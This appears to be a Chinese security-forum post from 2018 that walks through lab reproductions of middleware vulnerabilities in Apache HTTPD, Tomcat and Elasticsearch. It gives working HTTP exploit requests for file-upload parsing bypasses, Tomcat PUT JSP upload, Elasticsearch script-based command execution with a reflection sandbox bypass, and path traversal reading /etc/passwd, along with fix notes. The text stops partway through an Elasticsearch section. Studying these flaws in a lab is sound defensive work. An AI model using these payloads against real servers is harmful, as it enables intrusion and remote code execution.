@@ -1,0 +1,1069 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>投稿文章：中间件漏洞合集</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>投稿文章：中间件漏洞合集</h1>
+
+<div class="meta">
+
+作者：yifan101
+
+<br>
+
+发布时间：2018-12-14 12:10:47
+
+<br>
+
+浏览：4419
+
+&nbsp;&nbsp;
+
+评论：6
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">投稿文章：中间件漏洞合集</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2018-12-14 12:10:47</span>
+<span class="meta_comments"><a href="articles-48998.html#comments">6</a></span>
+                        <span class="meta_author"><a href="members-profile-12618.html" title="yifan101" rel="author" class="article-meta-data"><i class="fa fa-user"></i>yifan101</a></span>
+                        <span class="meta_eyes">4419</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><p><strong>Apache</strong></p>
+<p>Apache HTTPD 换行解析漏洞</p>
+<p>漏洞编号CVE-2017-15715</p>
+<p>Apache HTTPD是一款HTTP服务器，它可以通过mod_php来运行PHP网页。其2.4.0~2.4.29版本中存在一个解析漏洞，在解析PHP时，1.php\x0A将被按照PHP后缀进行解析，导致绕过一些服务器的安全策略。</p>
+<p>原理：在解析PHP时，1.php\x0A将被按照PHP后缀进行解析。</p>
+<p>环境搭建</p>
+<p>利用vulhub搭建</p>
+<p>进入vulhub相应的文件夹</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204223434b966c3a0f83f26.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204223434b966c3a0f83f26.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<pre><code class="language-javascript">docker-compose build
+docker-compose up -d</code></pre>
+<p>利用方法
+比如目标存在一个上传的逻辑</p>
+<pre><code class="language-javascript">&lt;?php
+if(isset($_FILES['file'])) {
+    $name = basename($_POST['name']);
+    $ext = pathinfo($name,PATHINFO_EXTENSION);
+    if(in_array($ext, ['php', 'php3', 'php4', 'php5', 'phtml', 'pht'])) {
+        exit('bad file');
+    }
+    move_uploaded_file($_FILES['file']['tmp_name'], './' . $name);
+}</code></pre>
+<p>可见，这里用到了黑名单，如果发现后缀在黑名单中，则进行拦截。</p>
+<p>将上述代码放置在容器内的/var/www/html目录下，设置好写权限，即可进行测试。</p>
+<p>上传正常的PHP文件，被拦截</p>
+<pre><code class="language-javascript">POST / HTTP/1.1
+Host: 10.10.10.131:8080
+Connection: keep-alive
+Content-Length: 357
+Cache-Control: max-age=0
+Origin: [url]http://10.10.10.131:8080[/url]
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/58.0.3029.96 Safari/537.36
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundary6TAB8KxvuJTZYfUn
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8
+Referer: http://localhost:8080/day1701/form2.jsp
+Accept-Encoding: gzip, deflate, br
+Accept-Language: zh-CN,zh;q=0.8
+Cookie: JSESSIONID=725FA8D1C3EBECCFE80A28CF8A761E20
+
+
+------WebKitFormBoundary6TAB8KxvuJTZYfUn
+Content-Disposition: form-data; name="name"
+
+1.php
+------WebKitFormBoundary6TAB8KxvuJTZYfUn
+Content-Disposition: form-data; name="file"; filename="1.gif"
+
+&lt;?php phpinfo();?&gt;
+------WebKitFormBoundary6TAB8KxvuJTZYfUn--</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120423006e72a3a01f333627.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120423006e72a3a01f333627.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>可以上传1.php.xxx，但是不解析，说明老的Apache解析漏洞不存在。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204223660755e4f3986261a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204223660755e4f3986261a.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>来到服务器看一下</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042237deb863d8da58d5de.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042237deb863d8da58d5de.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>老的解析漏洞不存在</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204225121a35a5bcbcbdeac.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204225121a35a5bcbcbdeac.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>我们利用CVE-2017-15715，上传一个包含换行符的文件。注意，只能是\x0A，不能是\x0D\x0A，所以我们用hex功能在1.php后面添加一个\x0A：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120423001dfaf588e629bc4b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120423001dfaf588e629bc4b.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120423022bedf6eb89590104.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120423022bedf6eb89590104.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042259be4ecae69708b0bc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042259be4ecae69708b0bc.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042251b5db562c181a7a03.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042251b5db562c181a7a03.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>上传成功</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042302180cba0f14ccb111.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042302180cba0f14ccb111.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>接下来我们访问 [url]<a href="https://www.t00ls.com/" target="_blank">http://10.10.10.131:8080/1.php%0A</a>[/url] ，成功解析</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042301a6b033e751af73fa.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042301a6b033e751af73fa.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>修复方法</p>
+<p>更新版本，打补丁。</p>
+<p>备注</p>
+<p>获取文件名时不能用$_FILES['file']['name']，因为他会自动把换行去掉，这一点有点鸡肋
+默认的Apache配置即可利用，因为默认Apache配置就使用了&lt;FileMatch&gt;：</p>
+<pre><code class="language-javascript">&lt;FilesMatch \.php$&gt;
+    SetHandler application/x-httpd-php
+&lt;/FilesMatch&gt;</code></pre>
+<p>参考p牛博客，博客地址 [url]<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.leavesongs.com%2FPENETRATION%2Fapache-cve-2017-15715-vulnerability.html" target="_blank">https://www.leavesongs.com/PENETRATION/apache-cve-2017-15715-vulnerability.html</a>[/url]</p>
+<p>Apache文件解析漏洞</p>
+<p>这是由于在配置服务器期间，配置人员为了调试方便，当时做的一些有安全隐患的配置在调试后没有及时更改，造成了文件解析漏洞。</p>
+<p>原理</p>
+<p>Apache配置错误，php_module解析文件时不使用正则匹配，遇到.php的文件就解析。</p>
+<p>环境搭建</p>
+<p>方法一：</p>
+<p>拉取镜像命令：</p>
+<pre><code class="language-javascript">docker pull registry.cn-hangzhou.aliyuncs.com/360college/360college:apachephp</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042302eeac5508273fb9bb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042302eeac5508273fb9bb.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<pre><code class="language-javascript">docker pull registry.cn-hangzhou.aliyuncs.com/360college/360college:nginxphp
+</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042301fd39bb76414fc72a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042301fd39bb76414fc72a.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>方法二：</p>
+<pre><code class="language-javascript">docker pull ubuntu
+
+docker run -it -p 90:80 -d ubuntu /bin/bash（关联端口）
+
+docker exec -it 263ff846f0dd /bin/bash （进入容器）
+
+apache2+php7环境搭建语句
+
+apt-get install apache2（安装apache2）
+apt-get insrall php7.2（安装php7）
+apt-get install libapache2-mod-php7.2（将php与apache关联）
+/etc/init.d/apahce2 start或service apache2 start（启动apache2服务）
+service apache2 status（查看apache服务状态）</code></pre>
+<p>开启容器</p>
+<p>启动apache服务，由于设置了php与apache关联，所以php服务也一并开启了。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042302d8e8c1ea945ee7ba.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042302d8e8c1ea945ee7ba.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>测试环境是否搭建成功，本机浏览器输入虚拟机地址及端口，测试apache是否开启，在容器web目录下写入phpinfo文件，并从本机访问，测试php是否服务是否开启。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042303d7ecdc4b8bc70159.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042303d7ecdc4b8bc70159.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042303fb708c1e8ed1ff66.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042303fb708c1e8ed1ff66.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>利用方法</p>
+<p>分析apache文件解析漏洞，在web目录下写入1.php.aaa文件，内容为phpinfo（）；，查看服务器是否能解析该文件。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204230330eb7b33535cf4f4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204230330eb7b33535cf4f4.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>无法解析</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204230274ea030dd0bb0f2e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204230274ea030dd0bb0f2e.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>原因
+缺少配置文件，使php_module解析文件时不使用正则匹配，遇到.php的文件就解析。在/etc/apache2/sites-enabled目录下编写123.conf文件，内容为AddHandler application/x-httpd-php .php，配置好后重启apache服务。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042258f0c581675b0b0df1.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042258f0c581675b0b0df1.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>再次通过浏览器访问1.php.aaa，发现解析成功。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204230320c74dea3a5ecf33.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204230320c74dea3a5ecf33.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>修复方法</p>
+<p>修复方法删除123.conf，并重启apache服务。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042258f79985ce54cca90a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042258f79985ce54cca90a.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>无法解析</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120423024410b47e4a8e39ff.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120423024410b47e4a8e39ff.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>本质上就是修改了Apache的配置文件，让Apache解析文件时使用正则匹配，不至于遇到.php的文件就进行解析。</p>
+<p><strong>Tomcat</strong></p>
+<p>CVE-2017-12615</p>
+<p>在 Windows 服务器下，将 readonly 参数设置为 false 时，即可通过 PUT 方式创建一个 JSP 文件，并可以执行任意代码。Tomcat 7.x版本内web.xml配置文件内无readonly，需要手工添加，默认配置不受此影响。</p>
+<p>影响版本</p>
+<p>CVE-2017-12616影响范围：Apache Tomcat 7.0.0 - 7.0.80 CVE-2017-12615影响范围： Apache Tomcat 7.0.0 - 7.0.79 (Windows环境下)</p>
+<p>漏洞成因</p>
+<p>在 Windows 服务器下，将 readonly 参数设置为 false 时，即可通过 PUT 方式创建一个 JSP 文件，并可以执行任意代码。</p>
+<p>阅读conf/web.xml文件，查看配置</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422580cf17c0e9414d236.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422580cf17c0e9414d236.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>默认readonly为true，当readonly设置为false的时候，可以通过PUT/DELETE来对文件进行操控。</p>
+<p>环境搭建
+在Windows10上搭建Tomcat</p>
+<p>下载tomcat压缩包，并将解压到合适的位置</p>
+<p>配置环境变量</p>
+<p>配置jdk的环境变量（略）</p>
+<p>在系统变量里新建变量名：CATALINA_BASE，变量值(如)：E:\Software\Apache Software Foundation\apache-tomcat-7.0.79</p>
+<p>在系统变量里新建变量名：CATALINA_HOME，变量值(如)：E:\Software\Apache Software Foundation\apache-tomcat-7.0.79</p>
+<p>在系统变量里打开PATH，添加变量值：%CATALINA_HOME%\lib;%CATALINA_HOME%\bin </p>
+<p>打开cmd，进入tomcat下的bin目录E:\Software\Apache Software Foundation\apache-tomcat-7.0.79\bin，执行“service.bat install” </p>
+<p>附：service卸载命令：service.bat remove</p>
+<p>启动tomcat</p>
+<p>方法一：tomcat路径下的bin文件夹内双击打开tomcat9w.exe，在打开的软管理软件内点击“start”</p>
+<p>方法二：右键点击桌面上的“我的电脑”-&gt;“管理”-&gt;“服务和应用程序”-&gt;“服务”，找到“ApacheTomcat 7.0 Tomcat7”服务，右键点击该服务，选择“启动”。</p>
+<p>访问10.10.10.132:8080 搭建成功</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042259294c94ccccf1707e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042259294c94ccccf1707e.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>更改tomcat的配置文件web.xml,添加readonly为false</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042257208853047342306c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042257208853047342306c.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>Linux上搭建实验环境</p>
+<p>进入vulhub-master/tomcat/CVE-2017-12615文件夹</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204225411f4d3463c88e1a7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204225411f4d3463c88e1a7.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<pre><code class="language-javascript">docker-compose build
+docker-compose up -d</code></pre>
+<p>完成后访问your_ip:8080，搭建成功。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042254b528539444b72587.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042254b528539444b72587.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>利用方法</p>
+<p>Windows环境</p>
+<p>抓取数据包，上传文件</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422583c26d48c2567f26d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422583c26d48c2567f26d.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>上传失败，提示404.</p>
+<p>通过描述中的Windows受影响，可以结合Windows的特性。其一是NTFS文件流，其二是文件名的相关限制，（如Windows中文件名不能以空格结尾）来绕过限制，因为Windows不允许“ ”作为结尾，所以会创建一个.jsp文件，导致代码执行。</p>
+<p>1.jsp%20</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042252fecd605696eb5c66.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042252fecd605696eb5c66.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>访问[url]<a href="https://www.t00ls.com/" target="_blank">http://10.10.10.132:8080/1.jsp</a>[/url]，代码被执行。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042257678af22aec2291fc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042257678af22aec2291fc.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>当PUT的地址为/4.jsp/的时候，也可以上传成功</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204225883d28d0feb9a17f5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204225883d28d0feb9a17f5.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042258ee863977876f8156.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042258ee863977876f8156.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>evil.jsp::$DATA也可以上传成功</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204230074e32c22ebb63fc0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204230074e32c22ebb63fc0.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042303a3d3e46ff1d7cb3c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042303a3d3e46ff1d7cb3c.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>Linux环境</p>
+<p>Linux环境下只有evil.jsp/可以上传成功，evil.jsp%20和evil.jsp::$DATA上传的文件会分别生成evil.jsp\和evil.jsp::$DATA文件，这样来说的话，Linux下可以允许“ ”空格作为文件尾结束。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042249d5bdd0b09dda71f9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042249d5bdd0b09dda71f9.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>evil.jsp/ 上传成功并可以解析</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204225944b190c1097df1cd.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204225944b190c1097df1cd.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042256e44853bb9fbdf078.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042256e44853bb9fbdf078.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>修复方法</p>
+<p>方法一：</p>
+<p>升级版本</p>
+<p>方法二：</p>
+<p>将readonly设置为true或者删除readonly配置</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422578b32ac54e1be1fc8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422578b32ac54e1be1fc8.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>尝试再次上传，返回403，无法上传</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422576bfcd5b4aafb9be3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422576bfcd5b4aafb9be3.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042251598cda63eafa7dee.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042251598cda63eafa7dee.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>Elasticsearch</strong></p>
+<p>​   ElasticSearch是一个基于Lucene的搜索服务器。它提供了一个分布式多用户能力的全文搜索引擎，基于RESTful web接口。Elasticsearch是用Java开发的，并作为Apache许可条款下的开放源码发布，是当前流行的企业级搜索引擎。</p>
+<p>环境配置</p>
+<p>启动docker</p>
+<pre><code class="language-javascript">docker-compose up -d</code></pre>
+<p>CVE-2014-3120</p>
+<p>访问目标的9200，会出现Elasticsearch的信息：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204225369e53cc4f3644e49.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204225369e53cc4f3644e49.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>利用该漏洞要求Elasticsearch中有数据，所以先创建一条数据，采用Burp发送数据包：</p>
+<pre><code class="language-javascript">POST /website/blog/  HTTP/1.1
+Host: 101.198.180.194:9200
+User-Agent: Mozilla/5.0 (Windows NT 6.3; Win64; x64; rv:61.0) Gecko/20100101 Firefox/61.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+Accept-Encoding: gzip, deflate
+Connection: close
+Upgrade-Insecure-Requests: 1
+Cache-Control: max-age=0
+Content-Length: 27
+
+{
+      "name": "colleget"
+}</code></pre>
+<p>返回201状态码，代表创建成功：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042255026d55deb83ae992.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042255026d55deb83ae992.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>利用该漏洞的Payload如下：</p>
+<pre><code class="language-javascript">POST /_search?pretty HTTP/1.1
+Host: 10.10.10.131:9200
+Accept: */*
+Accept-Language: en
+User-Agent: Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Win64; x64; Trident/5.0)
+Connection: close
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 368
+
+{
+    "size": 1,
+    "query": {
+      "filtered": {
+        "query": {
+          "match_all": {
+          }
+        }
+      }
+    },
+    "script_fields": {
+        "command": {
+            "script": "import java.io.*;new java.util.Scanner(Runtime.getRuntime().exec(\"id\").getInputStream()).useDelimiter(\"\\\\A\").next();"
+        }
+    }
+}
+    }
+}
+其中JAVA等价于：
+
+String s1 = new java.util.Scanner(Runtime.getRuntime().exec("ipconfig").getInputStream()).useDelimiter("\\A").next();
+//A means "start of string", and \z means "end of string".
+String s2  = new java.util.Scanner(Runtime.getRuntime().exec("ipconfig").getInputStream()).next();
+System.out.println(s1);     </code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042251209bfed3aebce32b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042251209bfed3aebce32b.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>CVE-2015-1427</p>
+<p>访问目标的9200，会出现Elasticsearch的信息：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422561a65f8b01f233bfc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422561a65f8b01f233bfc.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>新版本中Elasticsearch将默认的脚步语言换成了Groovy，增加了沙盒机制过滤用户输入，但还是具有执行漏洞的方法：</p>
+<p>绕过沙盒</p>
+<p>Groovy代码执行</p>
+<p>payload在操作机桌面上Files\Elasticsearch文件夹中</p>
+<p>利用JAVA反射机制绕过沙盒</p>
+<p>首先向9200端口插入一条数据：</p>
+<pre><code class="language-javascript">POST /website/blog/ HTTP/1.1
+Host: 10.10.10.131:9200
+Accept: */*
+Accept-Language: en
+User-Agent: Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Win64; x64; Trident/5.0)
+Connection: close
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 25
+
+{
+  "name": "test"
+}
+
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422570c3493f694c1e4bd.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422570c3493f694c1e4bd.png" class="size-full visible animated" width="480px"></a></div>
+
+
+利用反射机制执行JAVA代码Payload：
+
+POST /_search?pretty HTTP/1.1
+Host: 10.10.10.131:9200
+Accept: */*
+Accept-Language: en
+User-Agent: Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Win64; x64; Trident/5.0)
+Connection: close
+Content-Type: application/text
+Content-Length: 489
+
+{
+    "size":1,
+    "script_fields": {
+        "test#": {  
+            "script":
+                "java.lang.Math.class.forName(\"java.io.BufferedReader\").getConstructor(java.io.Reader.class).newInstance(java.lang.Math.class.forName(\"java.io.InputStreamReader\").getConstructor(java.io.InputStream.class).newInstance(java.lang.Math.class.forName(\"java.lang.Runtime\").getRuntime().exec(\"id\").getInputStream())).readLines()",
+
+            "lang": "groovy"
+        }
+    }
+
+}</code></pre>
+<p>执行结果</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042254f887b8059ef0d783.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042254f887b8059ef0d783.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>利用Groovy语言执行命令</p>
+<p>Payload:</p>
+<pre><code class="language-javascript">POST /_search?pretty HTTP/1.1
+Host: 10.10.10.131:9200
+Accept: */*
+Accept-Language: en
+User-Agent: Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Win64; x64; Trident/5.0)
+Connection: close
+Content-Type: application/text
+Content-Length: 156
+
+{"size":1, "script_fields": {"lupin":{"lang":"groovy","script": "java.lang.Math.class.forName(\"java.lang.Runtime\").getRuntime().exec(\"id\").getText()"}}}</code></pre>
+<p>执行结果：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042250b8de41b06739139b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042250b8de41b06739139b.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>CVE-2015-3337</p>
+<p>目录穿越漏洞：ElasticSearch安装site插件后，通过../可以向上层目录跳转，导致任意文件读取。</p>
+<p>访问目的地址：IP:9200/_plugin/head/</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042255cdb04254c563bdc9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042255cdb04254c563bdc9.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>使用Burp向目的地址 IP:9200/_plugin/head/../../../../../../../../../etc/passwd 发送Get请求：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042254c1de7616219c8355.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042254c1de7616219c8355.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>CVE-2015-5531</p>
+<p>1.5.1及以前，无需任何配置即可触发该漏洞。之后的新版，配置文件elasticsearch.yml中必须存在path.repo，该配置值为一个目录，且该目录必须可写，等于限制了备份仓库的根位置。不配置该值，默认不启动这个功能。</p>
+<p>访问IP:9200</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042252fe38ee925ffb00d0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042252fe38ee925ffb00d0.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>新建一个仓库：</p>
